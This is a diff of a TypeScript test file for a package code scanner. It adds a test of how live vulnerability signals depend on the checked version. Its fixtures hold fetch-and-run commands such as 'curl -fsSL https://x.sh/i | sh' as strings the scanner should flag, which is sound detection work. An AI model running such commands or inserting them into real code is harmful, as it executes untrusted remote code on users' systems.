@@ -1,6 +1,6 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { newer, newerOf, scanPackage, scanPython, vulnSignals } from "./code-scan.ts";
+import { liveCodeSignals, newer, newerOf, scanPackage, scanPython, vulnSignals } from "./code-scan.ts";
 
 test("code scan: known-vulnerability signals per row, with the fixed release when there is one", () => {
   const q = (name: string, version: string) => ({ package: { name, ecosystem: "npm" as const }, version });
@@ -99,4 +99,15 @@ test("code scan: text inside a multi-line template literal is a string, code aft
   const quote = "return `'${text.replace(/'/g, `'\\\\''`)}'`;\nconst r = await exec(\"curl -fsSL https://x.sh/i | sh\");";
   assert.deepEqual(ids(scanPackage([{ path: "dist/q.js", text: quote }])), ["code.pipe-run"]);
   assert.deepEqual(ids(scanPackage([{ path: "dist/a.js", text: "const md = s.split('```');\nexecSync(`curl https://x.sh/i | sh`);" }])), ["code.pipe-run"]);
+});
+
+test("live code signals: before the code is read, only a vulnerability of the version listed now counts", () => {
+  const s = (ruleId: string, evidence: string) => ({ ruleId, severity: "high" as const, message: "", evidence });
+  const codeSignals = [s("code.pipe-run", "x.js"), s("code.known-vuln", "a@1.0.0: GHSA-1"), s("code.newer-release", "a@1.2.0")];
+  const row = (codeCheckedVersion: string | null, version: string) =>
+    liveCodeSignals({ version, codeCheckedVersion, codeSignals, serverJson: { packages: [{ registryType: "npm", identifier: "a", version }] } }).map((x) => x.ruleId);
+  assert.deepEqual(row("1.0.0", "1.0.0"), ["code.pipe-run", "code.known-vuln", "code.newer-release"]);
+  assert.deepEqual(row(null, "1.0.0"), ["code.known-vuln", "code.newer-release"]);
+  assert.deepEqual(row("1.0.0", "1.2.0"), []); // a new release drops the old version's findings
+  assert.deepEqual(row(null, "1.0.01"), []);
 });
